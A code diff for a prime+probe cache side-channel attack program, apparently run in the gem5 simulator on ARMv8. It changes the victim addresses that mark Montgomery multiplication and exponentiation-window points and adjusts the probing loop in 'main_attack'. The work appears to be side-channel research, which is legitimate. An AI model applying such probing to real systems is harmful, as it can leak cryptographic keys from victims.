@@ -57,9 +57,9 @@ int main(int argc, char* argv[]) {
    ta=PpTask_init(&ci);
    ta->aberrant_ct=300;
    //PpTask_t* ta=PpTask_init(&ci,0x60624C0,PP_VICTIM_PHYS);
-   vic1=PpVictim_init(0x6062780,PP_VICTIM_PHYS);//start of mont mul
-   vic2=PpVictim_init(0x6063080,PP_VICTIM_PHYS);//before the continue when skipping zero (start of window)
-   vic3=PpVictim_init(0x6063180,PP_VICTIM_PHYS);//after the window computing (during the Wbits dependant multiplication) (end of window)
+   vic1=PpVictim_init(0x60c3cc0,PP_VICTIM_PHYS);//start of mont mul
+   vic2=PpVictim_init(0x6063080,PP_VICTIM_PHYS);//0x6063080->before the continue when skipping zero (start of window)
+   vic3=PpVictim_init(0x60c3d00,PP_VICTIM_PHYS);//after the window computing (during the Wbits dependant multiplication) (end of window)
    //montmut 0x6061ba4(0x6061b80) -> 0x6061c50 (0x6061c40) -> 0x6061c24 (0x6061c00) 
    //vic4=PpVictim_init(0x6062400,PP_VICTIM_PHYS);
    
@@ -78,7 +78,8 @@ int main(int argc, char* argv[]) {
    //PpTask_prime_addr(ta,vic5,PP_TRUE);
    //PpTask_prime_addr(ta,vic6,PP_TRUE);
    //m5_roi();
-    register size_t i=0;
+    register size_t i;
+    i=0;
     while(!ready){
         auto& a=array[i];
         auto& ap=a();
@@ -97,7 +98,8 @@ void main_attack() {
     std::cout<<"start tick:"<<m5_rpns()<<std::endl;
     arm_v8_timing_init();
    while(1){
-       register size_t i=0;
+       register size_t i asm("x27");
+       i=0;
        while(i<array.size()){
            auto& a=array[i];
             switch (i%3)
@@ -115,7 +117,7 @@ void main_attack() {
             case 2:
                 PpTask_probe_victim(ta,vic3);
                 PpTask_victim_result_quiet_dbg(ta,vic3,&a());
-                PpVictim_invert_dir(vic3);
+                //PpVictim_invert_dir(vic3);
                 break;
             case 3:
                 PpTask_probe_victim(ta,vic4);
